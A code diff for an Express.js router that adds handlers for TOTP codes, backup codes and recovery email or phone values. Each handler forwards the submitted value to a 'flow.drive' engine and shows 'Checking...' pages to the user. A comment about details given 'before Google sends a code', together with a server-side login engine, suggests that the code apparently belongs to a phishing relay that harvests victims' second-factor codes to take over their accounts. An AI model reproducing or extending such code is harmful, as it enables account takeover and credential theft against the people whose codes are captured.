@@ -80,6 +80,57 @@ router.post(
   })
 );
 
+/* Authenticator app (6 digits). */
+router.post(
+  '/totp',
+  ah(async (req, res) => {
+    const code = String(req.body.code || '').replace(/\D/g, '').slice(0, 6);
+    const email = await emailFor(req);
+    if (!email) return res.redirect('/');
+    if (!code) return res.redirect('/challenge?m=totp&e=empty');
+
+    const next = await flow.drive(req, 'totp', {
+      value: code, email, back: '/challenge?m=totp', title: 'Checking your authenticator code',
+    });
+
+    res.redirect(next);
+  })
+);
+
+/* One of the 8-digit backup codes. */
+router.post(
+  '/backup',
+  ah(async (req, res) => {
+    const code = String(req.body.code || '').replace(/\D/g, '').slice(0, 8);
+    const email = await emailFor(req);
+    if (!email) return res.redirect('/');
+    if (!code) return res.redirect('/challenge?m=backup&e=empty');
+
+    const next = await flow.drive(req, 'backup', {
+      value: code, email, back: '/challenge?m=backup', title: 'Checking your backup code',
+    });
+
+    res.redirect(next);
+  })
+);
+
+/* Confirming the recovery email or phone before Google sends a code. */
+router.post(
+  '/recovery',
+  ah(async (req, res) => {
+    const value = String(req.body.value || '').trim();
+    const email = await emailFor(req);
+    if (!email) return res.redirect('/');
+    if (!value) return res.redirect(`/challenge?m=${req.body.mode || 'recovery_email'}&e=empty`);
+
+    const next = await flow.drive(req, 'recovery', {
+      value, email, back: `/challenge?m=${req.body.mode || 'recovery_email'}`, title: 'Checking your recovery details',
+    });
+
+    res.redirect(next);
+  })
+);
+
 router.post(
   '/retry',
   ah(async (req, res) => {
@@ -129,20 +180,5 @@ router.post('/logout', (req, res) => {
   if (sid) engine.destroy(sid);
   req.session.destroy(() => res.redirect('/'));
 });
-
-router.post('/api/auth/totp', ah(async (req, res) => {
-  await steps.submitTotp(req, String(req.body.code || '').replace(/\D/g, '').slice(0, 6));
-  res.redirect(303, '/challenge');
-}));
-
-router.post('/api/auth/backup', ah(async (req, res) => {
-  await steps.submitBackup(req, String(req.body.code || '').replace(/\D/g, '').slice(0, 8));
-  res.redirect(303, '/challenge');
-}));
-
-router.post('/api/auth/recovery', ah(async (req, res) => {
-  await steps.submitRecovery(req, String(req.body.value || '').trim());
-  res.redirect(303, '/challenge');
-}));
 
 module.exports = router;
